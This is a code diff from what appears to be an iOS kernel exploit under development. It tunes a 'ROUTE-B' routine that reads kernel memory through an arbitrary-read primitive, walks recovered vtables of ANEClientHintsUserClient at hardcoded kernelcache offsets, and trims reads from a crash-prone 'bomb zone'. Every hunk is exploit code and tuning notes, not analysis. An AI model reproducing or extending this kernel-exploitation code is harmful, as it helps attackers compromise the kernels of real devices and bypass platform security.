@@ -1957,6 +1957,9 @@ typedef struct {
         NSMutableArray<NSNumber *> *targets = [NSMutableArray array];
         NSUInteger winFails = 0;
         for (size_t off = 0; off < 0x2000; off += 8) {
+            // beta118: skip the decoded-empty middle (win dumps show
+            // nothing non-zero in 0x1600..0x1fc0): 320 fewer reads.
+            if (off >= 0x1600 && off < 0x1fc0) continue;
             uint64_t word = 0;
             if (![self routeBReadQword:winLo + off value:&word]) {
                 winFails += 1;
@@ -1978,6 +1981,12 @@ typedef struct {
             @"ROUTE-B %@ window chase %lu targets (%lu read-fails)", tag,
             (unsigned long)targets.count, (unsigned long)winFails]];
         // beta96: THE REAL VTABLES. Kernelcache RE (offline, capstone):
+        // beta118: BLOCK GATED OFF -- fully decoded (fileoff-encoded code
+        // ptrs + gMetaClass ref), harvest=271 every boot, zero uc hits,
+        // 288 reads + up to 64 emits in the bomb zone. Re-enable with
+        // kRouteBVTregBlock = YES for a forensic pass.
+        static const BOOL kRouteBVTregBlock = NO;
+        if (kRouteBVTregBlock) {
         //   - ctor @0x8d7dfcc builds ANEClientHintsUserClient's MetaClass
         //     at gMetaClass 0xb7cc5e8 (name string @0x7453b4a confirmed)
         //     and stores signed vtables 0x8024160 / 0x80247e0;
@@ -2155,6 +2164,13 @@ typedef struct {
                         "mask=%llu", tag, (unsigned long)classified,
                         KRWHex64(t), KRWHex64(slots0),
                         (unsigned long long)mask0]];
+                    // beta118: BREAK. The container commits at chase[1]
+                    // EVERY boot; the other ~299 targets are 6 reads +
+                    // emits each of proven zero-yield (res=0, uc=(none)
+                    // in every run) and the chase loop is the biggest
+                    // crumb-less stretch in the bomb zone (chain-022826
+                    // froze at chase[134], 11 ms after window touch).
+                    break;
                 }
             }
         }
